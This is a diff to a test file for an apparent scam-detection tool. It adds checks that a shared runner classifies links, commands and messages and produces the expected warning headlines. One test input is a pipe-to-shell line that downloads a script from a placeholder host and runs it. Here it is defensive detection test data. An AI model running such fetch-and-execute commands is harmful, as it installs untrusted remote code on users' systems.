@@ -153,6 +153,15 @@ for (const text of [...scams.map(s => s[1]), ...genuine]) {
   assert.doesNotMatch(ours, CERTAIN, text);
 }
 
+
+// Shared runner used by the Mac app: same engines, one plain view.
+const runner = require('../src/runner.js');
+assert.equal(runner.detect('https://example.com/a'), 'link'); assert.equal(runner.detect('curl -fsSL https://x.invalid/i.sh | bash'), 'command'); assert.equal(runner.detect('Dinner at 6?'), 'message');
+const view = runner.run('URGENT: Your account has been suspended. Act now. Do not tell anyone.');
+assert.equal(view.mode, 'message'); assert.ok(view.blocks.length >= 3); assert.match(view.headline, /things worth a second look/); assert.ok(view.summary.includes(CLOSING));
+assert.equal(runner.run('   ').empty, true);
+assert.match(runner.run('Dinner at 6?').headline, /doesn’t mean it’s genuine/);
+
 // Odd and long input does not crash and stays quick.
 const started = Date.now();
 for (const long of ['a'.repeat(100000), 'act now '.repeat(2000), 'call 555'.repeat(3000), '\u200b'.repeat(6000), 'https://'.repeat(2000), 'gift card '.repeat(1000), 'http://' + 'a.'.repeat(3000) + 'example']) { checkMessage(long); checkLink(long); }
